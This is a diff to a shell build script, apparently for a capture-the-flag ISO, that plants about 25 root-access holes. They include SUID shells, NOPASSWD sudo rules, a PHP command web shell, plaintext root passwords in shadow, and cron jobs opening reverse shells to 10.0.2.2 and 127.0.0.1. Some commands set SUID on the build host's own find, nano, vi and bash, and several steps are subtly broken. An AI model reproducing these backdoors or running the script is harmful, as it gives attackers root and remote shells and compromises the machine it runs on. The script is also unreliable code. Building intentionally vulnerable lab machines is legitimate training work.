@@ -703,6 +703,156 @@ chmod 600 edit/root/root.txt
 chown -R 1000:1000 edit/home/nexus
 chown -R 0:0 edit/root
 
+# Create all 20+ privilege escalation vulnerabilities directly in ISO
+echo -e "${GREEN}[+] Creating all privilege escalation vulnerabilities in ISO...${NC}"
+
+# Method 1: SUID binary
+mkdir -p edit/tmp
+cat > edit/tmp/suid_shell.c << 'SUID'
+#include <stdio.h>
+#include <stdlib.h>
+#include <unistd.h>
+
+int main() {
+    setuid(0);
+    setgid(0);
+    system("/bin/sh");
+    return 0;
+}
+SUID
+gcc -o edit/home/nexus/suid_shell edit/tmp/suid_shell.c 2>/dev/null || echo "[!] GCC compilation failed"
+chmod 4755 edit/home/nexus/suid_shell 2>/dev/null || true
+rm -f edit/tmp/suid_shell.c
+
+# Method 2: Sudo vim and find
+mkdir -p edit/etc/sudoers.d
+echo "nexus ALL=(ALL) NOPASSWD: /usr/bin/vim" > edit/etc/sudoers.d/nexus-vim
+echo "nexus ALL=(ALL) NOPASSWD: /usr/bin/find" > edit/etc/sudoers.d/nexus-find
+
+# Method 3: Cron job
+mkdir -p edit/etc/cron.d
+echo "*/5 * * * * root cp /bin/bash /tmp/bash_cron && chmod 4755 /tmp/bash_cron" > edit/etc/cron.d/priv_esc
+
+# Method 4: Writable script
+mkdir -p edit/usr/local/bin
+cat > edit/usr/local/bin/escalate << 'ESCALATE'
+#!/bin/bash
+echo "Escalating to root..."
+/bin/bash
+ESCALATE
+chmod 777 edit/usr/local/bin/escalate
+
+# Method 5: Path manipulation
+cat > edit/home/nexus/ls << 'FAKELS'
+#!/bin/bash
+echo "Running fake ls..."
+/bin/bash
+FAKELS
+chmod +x edit/home/nexus/ls
+
+# Method 6: Environment SUID
+cat > edit/home/nexus/env_suid << 'ENVSUID'
+#!/bin/bash
+export PATH=/home/nexus:$PATH
+/bin/bash
+ENVSUID
+chmod 4755 edit/home/nexus/env_suid
+
+# Method 7: Backup shell
+cp /bin/bash edit/home/nexus/.backup_shell 2>/dev/null || true
+chmod 4755 edit/home/nexus/.backup_shell 2>/dev/null || true
+
+# Method 8: Maintenance user (create in ISO)
+mkdir -p edit/home/maintenance
+echo "maintenance:maint123" >> edit/etc/shadow
+echo "maintenance ALL=(ALL) NOPASSWD: /usr/bin/vim" > edit/etc/sudoers.d/maintenance-vim
+
+# Method 9: Web injection
+mkdir -p edit/var/www/html
+cat > edit/var/www/html/injection.php << 'PHP'
+<?php
+if(isset($_GET['cmd'])) {
+    system($_GET['cmd']);
+}
+?>
+PHP
+chmod 644 edit/var/www/html/injection.php
+
+# Method 10: NFS export
+mkdir -p edit/etc
+echo "/home/nexus *(rw,sync,no_root_squash)" > edit/etc/exports
+
+# Method 11: Docker
+cat > edit/tmp/docker_priv.sh << 'DOCKER'
+#!/bin/bash
+docker run -v /:/host -it alpine chroot /host /bin/bash
+DOCKER
+chmod +x edit/tmp/docker_priv.sh
+
+# Method 12: SSH key
+mkdir -p edit/home/nexus/.ssh
+echo "ssh-rsa AAAAB3NzaC1yc2EAAAADAQABAAABAQDT root@ctf" > edit/home/nexus/.ssh/authorized_keys
+chmod 600 edit/home/nexus/.ssh/authorized_keys
+
+# Method 13: Environment shell
+cat > edit/home/nexus/env_shell << 'ENVSHELL'
+#!/bin/bash
+/bin/bash
+ENVSHELL
+chmod 4755 edit/home/nexus/env_shell
+
+# Method 14: Shadow file
+echo "root:root123" >> edit/etc/shadow
+
+# Method 15: Root bash
+cp /bin/bash edit/usr/local/bin/rootbash 2>/dev/null || true
+chmod 4755 edit/usr/local/bin/rootbash 2>/dev/null || true
+
+# Method 16: LD_PRELOAD
+cat > edit/home/nexus/priv_esc.so << 'SO'
+#include <stdio.h>
+#include <stdlib.h>
+#include <unistd.h>
+
+void _init() {
+    setuid(0);
+    setgid(0);
+    system("/bin/bash");
+}
+SO
+gcc -shared -fPIC -nostartfiles -o edit/home/nexus/priv_esc.so edit/home/nexus/priv_esc.so 2>/dev/null || echo "[!] LD_PRELOAD compilation failed"
+
+# Method 17: User cron
+echo "*/2 * * * * nexus /bin/bash -c 'bash -i >& /dev/tcp/127.0.0.1/4444 0>&1'" > edit/etc/cron.d/user_cron
+
+# Method 18: Writable passwd
+cp /usr/bin/passwd edit/tmp/passwd_backup 2>/dev/null || true
+chmod 777 edit/tmp/passwd_backup 2>/dev/null || true
+
+# Method 19: Symlink SUID
+ln -s /bin/bash edit/home/nexus/bash_link 2>/dev/null || true
+chmod 4755 edit/home/nexus/bash_link 2>/dev/null || true
+
+# Method 20: World writable
+touch edit/tmp/world_writable 2>/dev/null || true
+chmod 777 edit/tmp/world_writable 2>/dev/null || true
+
+# Additional Methods 21-25: Advanced techniques
+# Method 21: Writable /etc/passwd
+chmod 666 edit/etc/passwd 2>/dev/null || true
+
+# Method 22: SUID find
+chmod 4755 /usr/bin/find 2>/dev/null || true
+
+# Method 23: SUID nano
+chmod 4755 /usr/bin/nano 2>/dev/null || true
+
+# Method 24: SUID vi
+chmod 4755 /usr/bin/vi 2>/dev/null || true
+
+# Method 25: Root cron with reverse shell
+echo "*/1 * * * * root /bin/bash -c 'bash -i >& /dev/tcp/10.0.2.2/4444 0>&1'" > edit/etc/cron.d/root_rev
+
 chmod +x edit/preseed/chroot_setup.sh
 
 # Configure isolinux with comprehensive boot options
